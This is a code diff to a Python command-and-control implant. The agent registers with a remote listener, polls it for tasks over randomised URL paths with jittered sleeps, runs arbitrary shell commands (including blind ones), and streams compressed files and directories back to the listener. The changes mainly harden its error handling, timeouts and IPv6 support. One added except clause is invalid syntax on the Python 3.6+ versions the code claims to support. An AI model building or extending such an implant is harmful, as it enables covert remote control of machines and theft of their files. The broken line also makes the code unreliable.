@@ -78,7 +78,7 @@ def kill_capability(context):
         success=True,
         message="Agent is killing itself...",
     )
-    exit()
+    sys.exit(0)
 
 
 def delay_capability(context):
@@ -101,7 +101,6 @@ def shell_capability(context):
     timeout = context.arguments["timeout"]
     blind = context.arguments["blind"]
     shell = context.arguments["shell"]
-    expand = context.arguments["expand"]
 
     if shell and not os.path.exists(shell):
         context.connection.post_task_message_to_listener(
@@ -114,39 +113,6 @@ def shell_capability(context):
         )
         return
 
-    if command[:3].lstrip().lower() == "cd ":
-        directory_to_change_to = command.replace("cd ", "", 1)
-        if expand:
-            directory_to_change_to = os.path.expandvars(directory_to_change_to)
-        try:
-            os.chdir(directory_to_change_to)
-        except FileNotFoundError:
-            context.connection.post_task_message_to_listener(
-                task_id=context.task_id,
-                success=False,
-                message=(
-                    f"Failed to change to directory '{directory_to_change_to}'. "
-                    "Directory does not exist."
-                ),
-            )
-            return
-        except NotADirectoryError:
-            context.connection.post_task_message_to_listener(
-                task_id=context.task_id,
-                success=False,
-                message=(
-                    f"Failed to change to directory '{directory_to_change_to}'. Path "
-                    "is not a directory."
-                ),
-            )
-            return
-        context.connection.post_task_message_to_listener(
-            task_id=context.task_id,
-            success=True,
-            message=f"Changed to directory '{directory_to_change_to}'",
-        )
-        return
-
     if platform.system() == "Windows" and shell is None:
         if os.path.exists(
             "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
@@ -156,11 +122,19 @@ def shell_capability(context):
             shell = "C:\\Windows\\System32\\cmd.exe"
 
     if blind:
-        subprocess.Popen(
-            command,
-            shell=True,
-            executable=shell,
-        )
+        try:
+            subprocess.Popen(
+                command,
+                shell=True,
+                executable=shell,
+            )
+        except OSError as exc:
+            context.connection.post_task_message_to_listener(
+                task_id=context.task_id,
+                success=False,
+                message=f"Failed to execute command '{command}'. {exc}",
+            )
+            return
         output = f"Executed command '{command}' blind."
     else:
         try:
@@ -180,6 +154,13 @@ def shell_capability(context):
                     f"Failed to execute command '{command}'. Command timed out "
                     f"after {timeout} second(s)."
                 ),
+            )
+            return
+        except OSError as exc:
+            context.connection.post_task_message_to_listener(
+                task_id=context.task_id,
+                success=False,
+                message=f"Failed to execute command '{command}'. {exc}",
             )
             return
 
@@ -213,25 +194,25 @@ def download_capability(context):
 
     def send_file(file_path, relative_path=None):
         try:
-            context.connection.post_task_message_to_listener(
-                task_id=context.task_id,
-                success=True,
-                data={
-                    "type": "file",
-                    # Exclude the base dir within the relative path
-                    "path": relative_path
-                    if relative_path
-                    else os.path.basename(file_path),
-                    "size": os.path.getsize(file_path),
-                },
-            )
             with open(file_path, mode="rb") as file:
+                file_size = os.fstat(file.fileno()).st_size
+                context.connection.post_task_message_to_listener(
+                    task_id=context.task_id,
+                    success=True,
+                    data={
+                        "type": "file",
+                        # Exclude the base dir within the relative path
+                        "path": relative_path.replace(os.sep, "/")
+                        if relative_path
+                        else os.path.basename(os.path.abspath(file_path)),
+                        "size": file_size,
+                    },
+                )
                 while True:
                     chunk = file.read(chunk_size)
                     if not chunk:
                         break
-                    if compression_level:
-                        chunk = zlib.compress(chunk, level=compression_level)
+                    chunk = zlib.compress(chunk, level=compression_level)
                     context.connection.post_task_message_to_listener(
                         task_id=context.task_id,
                         success=True,
@@ -247,50 +228,89 @@ def download_capability(context):
                     "type": "end_of_file",
                 },
             )
-        except PermissionError:
+            return True
+        except OSError as exc:
             context.connection.post_task_message_to_listener(
                 task_id=context.task_id,
                 success=False,
-                message=f"Permission denied reading file '{file_path}'.",
+                message=f"Failed to read file '{file_path}': {exc}",
             )
+            return False
 
     def send_directory(directory_path):
+        def has_files(path):
+            def _raise_error(exc):
+                raise exc
+
+            for _, _, walk_files in os.walk(path, onerror=_raise_error):
+                if walk_files:
+                    return True
+            return False
+
+        dir_name = os.path.basename(os.path.abspath(directory_path)) or directory_path
         context.connection.post_task_message_to_listener(
             task_id=context.task_id,
             success=True,
-            data={"type": "directory", "path": os.path.basename(directory_path)},
+            data={"type": "directory", "path": dir_name},
         )
         for root, dirs, files in os.walk(directory_path):
-            for directory in dirs:
-                dir_path = os.path.join(root, directory)
-                if ignore_empty_dirs and not os.listdir(dir_path):
-                    continue
-                context.connection.post_task_message_to_listener(
-                    task_id=context.task_id,
-                    success=True,
-                    data={
-                        "type": "directory",
-                        # Exclude the base dir within the relative path
-                        "path": os.path.relpath(dir_path),
-                    },
-                )
+            if recursive:
+                kept_dirs = []
+                for directory in dirs:
+                    dir_path = os.path.join(root, directory)
+                    if ignore_empty_dirs:
+                        try:
+                            if not has_files(dir_path):
+                                continue
+                        except OSError as exc:
+                            context.connection.post_task_message_to_listener(
+                                task_id=context.task_id,
+                                success=False,
+                                message=(
+                                    f"Failed to inspect directory '{dir_path}': {exc}"
+                                ),
+                            )
+                            return False
+                    kept_dirs.append(directory)
+                    context.connection.post_task_message_to_listener(
+                        task_id=context.task_id,
+                        success=True,
+                        data={
+                            "type": "directory",
+                            # Exclude the base dir within the relative path
+                            "path": os.path.relpath(dir_path, directory_path).replace(
+                                os.sep, "/"
+                            ),
+                        },
+                    )
+                dirs[:] = kept_dirs
             for file in files:
                 file_path = os.path.join(root, file)
                 relative_path = os.path.relpath(file_path, directory_path)
-                send_file(file_path=file_path, relative_path=relative_path)
+                if not send_file(file_path=file_path, relative_path=relative_path):
+                    return False
             if not recursive:
                 break
+        return True
 
     if os.path.isfile(source):
-        send_file(file_path=source)
+        transfer_succeeded = send_file(file_path=source)
+    elif os.path.isdir(source):
+        transfer_succeeded = send_directory(directory_path=source)
     else:
-        send_directory(directory_path=source)
+        context.connection.post_task_message_to_listener(
+            task_id=context.task_id,
+            success=False,
+            message=f"Failed to start download. Path '{source}' is not a file or directory.",
+        )
+        return
 
-    context.connection.post_task_message_to_listener(
-        task_id=context.task_id,
-        success=True,
-        data={"type": "end_of_transfer"},
-    )
+    if transfer_succeeded:
+        context.connection.post_task_message_to_listener(
+            task_id=context.task_id,
+            success=True,
+            data={"type": "end_of_transfer"},
+        )
 
 
 def upload_capability(context):
@@ -315,87 +335,109 @@ def upload_capability(context):
     )
 
     header = context.connection.get_task_input_message_from_listener()
+    if header.data.get("type") == "abort":
+        return
 
-    is_dir = header.data["type"] == "directory"
+    is_dir = header.data.get("type") == "directory"
     current_file_handle = None
+    error_message = None
 
-    # Ensure root destination exists if it's meant to be a directory upload
-    if is_dir:
-        os.makedirs(destination, exist_ok=True)
-
-    while True:
-        response = context.connection.get_task_input_message_from_listener()
-
-        msg_type = response.data.get("type")
-
-        if msg_type == "file":
-            if current_file_handle:
-                current_file_handle.close()
-
-            relative_path = response.data["path"]
-
-            if is_dir:
-                # Uploading a directory: reconstruct path
-                current_file_path = os.path.join(destination, relative_path)
-            else:
-                # Uploading a single file: check if destination is meant to be a folder
-                if os.path.isdir(destination):
-                    current_file_path = os.path.join(destination, relative_path)
-                else:
-                    current_file_path = destination
-
-            # Ensure the parent directory for the incoming file exists
-            parent_dir = os.path.dirname(current_file_path)
-            if parent_dir:
-                os.makedirs(parent_dir, exist_ok=True)
-
+    try:
+        # Ensure root destination exists if it's meant to be a directory upload
+        if is_dir:
             try:
-                current_file_handle = open(current_file_path, "wb")
-            except PermissionError:
-                context.connection.post_task_message_to_listener(
-                    task_id=context.task_id,
-                    success=False,
-                    message=f"Permission denied writing to '{current_file_path}'.",
-                )
-                return
-        elif msg_type == "chunk":
-            try:
-                # Decode and write the chunk
-                chunk = zlib.decompress(response.payload)
-                if current_file_handle:
-                    current_file_handle.write(chunk)
-            except zlib.error as exc:
-                context.connection.post_task_message_to_listener(
-                    task_id=context.task_id,
-                    success=False,
-                    message=f"Failed to decompress file chunk: {exc}",
-                )
+                os.makedirs(destination, exist_ok=True)
+            except OSError as exc:
+                error_message = f"Failed to create directory '{destination}': {exc}"
+
+        while True:
+            response = context.connection.get_task_input_message_from_listener()
+
+            msg_type = response.data.get("type")
+
+            if msg_type == "abort":
+                break
+
+            if msg_type == "end_of_transfer":
                 if current_file_handle:
                     current_file_handle.close()
-                return
-        elif msg_type == "directory":
-            # Reconstruct and create empty/nested directories
-            dir_path = os.path.join(destination, response.data["path"])
-            os.makedirs(dir_path, exist_ok=True)
-        elif msg_type == "end_of_file":
-            if current_file_handle:
-                current_file_handle.close()
-                current_file_handle = None
-        elif msg_type == "end_of_transfer":
-            if current_file_handle:
-                current_file_handle.close()
-            context.connection.post_task_message_to_listener(
-                task_id=context.task_id,
-                success=True,
-            )
-            break
-        else:
-            context.connection.post_task_message_to_listener(
-                task_id=context.task_id,
-                success=False,
-                message=f"Unknown message type received during upload: {msg_type}",
-            )
-            break
+                    current_file_handle = None
+                if error_message is not None:
+                    context.connection.post_task_message_to_listener(
+                        task_id=context.task_id,
+                        success=False,
+                        message=error_message,
+                    )
+                else:
+                    context.connection.post_task_message_to_listener(
+                        task_id=context.task_id,
+                        success=True,
+                    )
+                break
+
+            if error_message is not None:
+                # Drain remaining messages for this transfer until end_of_transfer or
+                # abort so no orphaned TaskInputMessages remain queued for the next task.
+                continue
+
+            if msg_type == "file":
+                if current_file_handle:
+                    current_file_handle.close()
+                    current_file_handle = None
+
+                relative_path = response.data["path"].replace("/", os.sep)
+
+                if is_dir:
+                    # Uploading a directory: reconstruct path
+                    current_file_path = os.path.join(destination, relative_path)
+                else:
+                    # Uploading a single file: check if destination is meant to be a folder
+                    if os.path.isdir(destination):
+                        current_file_path = os.path.join(destination, relative_path)
+                    else:
+                        current_file_path = destination
+
+                try:
+                    # Ensure the parent directory for the incoming file exists
+                    parent_dir = os.path.dirname(current_file_path)
+                    if parent_dir:
+                        os.makedirs(parent_dir, exist_ok=True)
+                    current_file_handle = open(current_file_path, "wb")
+                except OSError as exc:
+                    error_message = (
+                        f"Failed to open '{current_file_path}' for writing: {exc}"
+                    )
+            elif msg_type == "chunk":
+                try:
+                    # Decode and write the chunk
+                    chunk = zlib.decompress(response.payload)
+                    if current_file_handle:
+                        current_file_handle.write(chunk)
+                except (zlib.error, OSError) as exc:
+                    if current_file_handle:
+                        current_file_handle.close()
+                        current_file_handle = None
+                    error_message = f"Failed to write file chunk: {exc}"
+            elif msg_type == "directory":
+                # Reconstruct and create empty/nested directories
+                dir_path = os.path.join(
+                    destination, response.data["path"].replace("/", os.sep)
+                )
+                try:
+                    os.makedirs(dir_path, exist_ok=True)
+                except OSError as exc:
+                    error_message = f"Failed to create directory '{dir_path}': {exc}"
+            elif msg_type == "end_of_file":
+                if current_file_handle:
+                    current_file_handle.close()
+                    current_file_handle = None
+            else:
+                error_message = (
+                    f"Unknown message type received during upload: {msg_type}"
+                )
+    finally:
+        if current_file_handle:
+            current_file_handle.close()
 
 
 def open_capability(context):
@@ -409,16 +451,29 @@ def open_capability(context):
                 success=False,
                 message=f"Failed to open file '{path}': {exc}",
             )
+            return
     else:
         cmd = ["open", path] if sys.platform == "darwin" else ["xdg-open", path]
         try:
-            subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-        except FileNotFoundError as e:
+            subprocess.Popen(
+                cmd,
+                stdin=subprocess.DEVNULL,
+                stdout=subprocess.DEVNULL,
+                stderr=subprocess.DEVNULL,
+            )
+        except OSError as exc:
             context.connection.post_task_message_to_listener(
                 task_id=context.task_id,
                 success=False,
-                message=f"Failed to open file '{path}': {e}",
+                message=f"Failed to open file '{path}': {exc}",
             )
+            return
+
+    context.connection.post_task_message_to_listener(
+        task_id=context.task_id,
+        success=True,
+        message=f"Opened '{path}'.",
+    )
 
 
 def cd_capability(context):
@@ -428,7 +483,7 @@ def cd_capability(context):
 
     try:
         os.chdir(path)
-    except (FileNotFoundError, NotADirectoryError, PermissionError) as exc:
+    except OSError as exc:
         context.connection.post_task_message_to_listener(
             task_id=context.task_id,
             success=False,
@@ -445,17 +500,20 @@ def cd_capability(context):
 
 def pwd_capability(context):
     try:
-        context.connection.post_task_message_to_listener(
-            task_id=context.task_id,
-            success=True,
-            message=os.getcwd(),
-        )
-    except FileNotFoundError as exc:
+        cwd = os.getcwd()
+    except OSError as exc:
         context.connection.post_task_message_to_listener(
             task_id=context.task_id,
             success=False,
             message=f"Failed to get current working directory. {exc}",
         )
+        return
+
+    context.connection.post_task_message_to_listener(
+        task_id=context.task_id,
+        success=True,
+        message=cwd,
+    )
 
 
 def ls_capability(context):
@@ -469,21 +527,31 @@ def ls_capability(context):
         entries = []
         with os.scandir(path) as dir_entry_iter:
             for entry in dir_entry_iter:
-                st = entry.stat(follow_symlinks=False)
+                try:
+                    st = entry.stat(follow_symlinks=False)
+                except OSError:
+                    continue
+                try:
+                    mod_time = datetime.fromtimestamp(
+                        st.st_mtime,
+                        tz=timezone.utc,  # noqa: UP017 (the agent supports Python 3.6+)
+                    ).isoformat()
+                except OSError, OverflowError, ValueError:
+                    mod_time = datetime.fromtimestamp(
+                        0,
+                        tz=timezone.utc,  # noqa: UP017 (the agent supports Python 3.6+)
+                    ).isoformat()
                 entries.append(
                     {
                         "name": entry.name,
                         "is_dir": entry.is_dir(follow_symlinks=False),
                         "is_symlink": entry.is_symlink(),
                         "size": st.st_size,
-                        "mod_time": datetime.fromtimestamp(
-                            st.st_mtime,
-                            tz=timezone.utc,  # noqa: UP017 (the agent supports Python 3.6+)
-                        ).isoformat(),
+                        "mod_time": mod_time,
                         "mode": stat.filemode(st.st_mode),
                     }
                 )
-    except (FileNotFoundError, PermissionError, NotADirectoryError) as exc:
+    except OSError as exc:
         context.connection.post_task_message_to_listener(
             task_id=context.task_id,
             success=False,
@@ -503,14 +571,9 @@ def cat_capability(context):
     path = context.arguments["path"]
 
     try:
-        with open(path) as file:
+        with open(path, encoding="utf-8") as file:
             content = file.read()
-    except (
-        FileNotFoundError,
-        PermissionError,
-        UnicodeDecodeError,
-        IsADirectoryError,
-    ) as exc:
+    except (OSError, UnicodeDecodeError) as exc:
         context.connection.post_task_message_to_listener(
             task_id=context.task_id,
             success=False,
@@ -532,20 +595,17 @@ def rm_capability(context):
         path = os.path.expandvars(path)
 
     try:
-        if os.path.isdir(path):
+        is_junction = getattr(os.path, "isjunction", lambda p: False)(path)
+        if is_junction:
+            os.rmdir(path)
+        elif os.path.isdir(path) and not os.path.islink(path):
             if recursive:
                 shutil.rmtree(path)
             else:
                 os.rmdir(path)
         else:
             os.remove(path)
-    except (
-        FileNotFoundError,
-        NotADirectoryError,
-        IsADirectoryError,
-        PermissionError,
-        OSError,
-    ) as exc:
+    except OSError as exc:
         context.connection.post_task_message_to_listener(
             task_id=context.task_id,
             success=False,
@@ -571,13 +631,7 @@ def mv_capability(context):
 
     try:
         shutil.move(source, destination)
-    except (
-        FileNotFoundError,
-        NotADirectoryError,
-        IsADirectoryError,
-        PermissionError,
-        shutil.Error,
-    ) as exc:
+    except (OSError, shutil.Error) as exc:
         context.connection.post_task_message_to_listener(
             task_id=context.task_id,
             success=False,
@@ -617,8 +671,27 @@ def cp_capability(context):
     try:
         if os.path.isdir(source):
             if recursive:
-                if os.path.exists(destination):
-                    shutil.rmtree(destination)
+                src_real = os.path.realpath(source)
+                dst_real = os.path.realpath(destination)
+                try:
+                    common = os.path.commonpath([src_real, dst_real])
+                except ValueError:
+                    common = None
+                if common == src_real or common == dst_real:
+                    context.connection.post_task_message_to_listener(
+                        task_id=context.task_id,
+                        success=False,
+                        message=(
+                            f"Failed to copy '{source}' to '{destination}'. "
+                            "Source and destination directories overlap."
+                        ),
+                    )
+                    return
+                if os.path.lexists(destination):
+                    if os.path.isdir(destination) and not os.path.islink(destination):
+                        shutil.rmtree(destination)
+                    else:
+                        os.remove(destination)
                 shutil.copytree(source, destination)
             else:
                 context.connection.post_task_message_to_listener(
@@ -633,7 +706,7 @@ def cp_capability(context):
                 return
         else:
             shutil.copy2(source, destination)
-    except (FileNotFoundError, PermissionError) as exc:
+    except (OSError, shutil.Error) as exc:
         context.connection.post_task_message_to_listener(
             task_id=context.task_id,
             success=False,
@@ -801,7 +874,12 @@ class Connection:
         self.results_url_paths = results_url_paths
         self.registration_url_paths = registration_url_paths
 
-        self._listener_base_url = f"http://{self.remote_host}:{self.remote_port}"
+        host = (
+            f"[{self.remote_host}]"
+            if ":" in self.remote_host and not self.remote_host.startswith("[")
+            else self.remote_host
+        )
+        self._listener_base_url = f"http://{host}:{self.remote_port}"
         self._agent_id = None
 
     def register_with_listener(self, agent_data):
@@ -811,8 +889,8 @@ class Connection:
             method="POST",
             headers=EXTRA_HEADERS,
         )
-        agent_id_response = urllib.request.urlopen(register_request)
-        agent_id = json.loads(agent_id_response.read().decode())["agent_id"]
+        with urllib.request.urlopen(register_request, timeout=30) as agent_id_response:
+            agent_id = json.loads(agent_id_response.read().decode())["agent_id"]
         self._agent_id = agent_id
         return agent_id
 
@@ -820,12 +898,12 @@ class Connection:
         if self._agent_id is None:
             raise RuntimeError("Agent not registered with listener")
 
-        get_task_message_request = urllib.request.Request(
-            f"{self._listener_base_url}{random.choice(self.tasks_url_paths)}",
-            headers={"Cookie": self._agent_id, **EXTRA_HEADERS},
-        )
         while True:
-            with urllib.request.urlopen(get_task_message_request) as resp:
+            get_task_message_request = urllib.request.Request(
+                f"{self._listener_base_url}{random.choice(self.tasks_url_paths)}",
+                headers={**EXTRA_HEADERS, "Cookie": self._agent_id},
+            )
+            with urllib.request.urlopen(get_task_message_request, timeout=30) as resp:
                 if resp.status != 200:
                     sleep_random(self.sleep_time, self.sleep_time_jitter)
                     continue
@@ -860,10 +938,12 @@ class Connection:
                             payload = part.get_payload(decode=True)
                         else:
                             raise RuntimeError(f"Unexpected part name: {name}")
+                    if task_message_json is None:
+                        raise ValueError("Multipart response missing 'json' part")
                 else:
                     raise ValueError(f"Unexpected content type: {content_type}")
 
-            logging.debug(f"GET {task_message_json}", task_message_json)  # DEBUG
+            logging.debug("GET %s", task_message_json)  # DEBUG
             if "command" in task_message_json and "arguments" in task_message_json:
                 return TaskLaunchMessage(
                     task_message_json["task_id"],
@@ -955,14 +1035,16 @@ class Connection:
                 "Content-Type": "application/json",
             }
 
-        urllib.request.urlopen(
+        with urllib.request.urlopen(
             urllib.request.Request(
                 f"{self._listener_base_url}{random.choice(self.results_url_paths)}",
                 data=data,
                 headers=headers,
                 method="POST",
-            )
-        )
+            ),
+            timeout=30,
+        ):
+            pass
         logging.debug(  # DEBUG
             f"POST {task_output_message_json} {len(payload) if payload else 0} "  # DEBUG
             "payload byte(s)"  # DEBUG
@@ -1056,9 +1138,21 @@ class Agent:
                         self._sleep()
 
                 while True:
-                    task_launch_message = (
-                        self.connection.get_task_launch_message_from_listener()
-                    )
+                    try:
+                        task_launch_message = (
+                            self.connection.get_task_launch_message_from_listener()
+                        )
+                    except urllib.error.HTTPError as exc:
+                        if exc.code == 401:
+                            break
+                        logging.error(exc, exc_info=exc)  # DEBUG
+                        self._sleep()
+                        continue
+                    except urllib.error.URLError as exc:
+                        logging.error(exc, exc_info=exc)  # DEBUG
+                        self._sleep()
+                        continue
+
                     disconnect = False
                     command = task_launch_message.command
                     capability_context = CapabilityContext(
@@ -1066,22 +1160,26 @@ class Agent:
                         connection=self.connection,
                     )
 
-                    if command in self.capability_dispatch:
-                        self.capability_dispatch[command](capability_context)
-                    elif command == "disconnect":
-                        disconnect = disconnect_capability(capability_context)
-                        if disconnect:
-                            break
-                    else:
-                        try:
+                    try:
+                        if command in self.capability_dispatch:
+                            self.capability_dispatch[command](capability_context)
+                        elif command == "disconnect":
+                            disconnect = disconnect_capability(capability_context)
+                        else:
                             self.module_loader.run_module(
                                 module_name=command,
                                 context=capability_context,
                             )
-                        except urllib.error.URLError:
-                            raise
-                        except Exception as exc:
-                            logging.error(exc, exc_info=exc)  # DEBUG
+                    except urllib.error.HTTPError as exc:
+                        if exc.code == 401:
+                            break
+                        logging.error(exc, exc_info=exc)  # DEBUG
+                    except urllib.error.URLError as exc:
+                        logging.error(exc, exc_info=exc)  # DEBUG
+                        pass
+                    except Exception as exc:
+                        logging.error(exc, exc_info=exc)  # DEBUG
+                        try:
                             self.connection.post_task_message_to_listener(
                                 task_id=capability_context.task_id,
                                 success=False,
@@ -1094,6 +1192,13 @@ class Agent:
                                     "message": str(exc),
                                 },
                             )
+                        except urllib.error.HTTPError as post_exc:
+                            if post_exc.code == 401:
+                                break
+                            logging.error(post_exc, exc_info=post_exc)  # DEBUG
+                        except urllib.error.URLError as post_exc:
+                            logging.error(post_exc, exc_info=post_exc)  # DEBUG
+                            pass
                     if disconnect:
                         break
                     self._sleep()
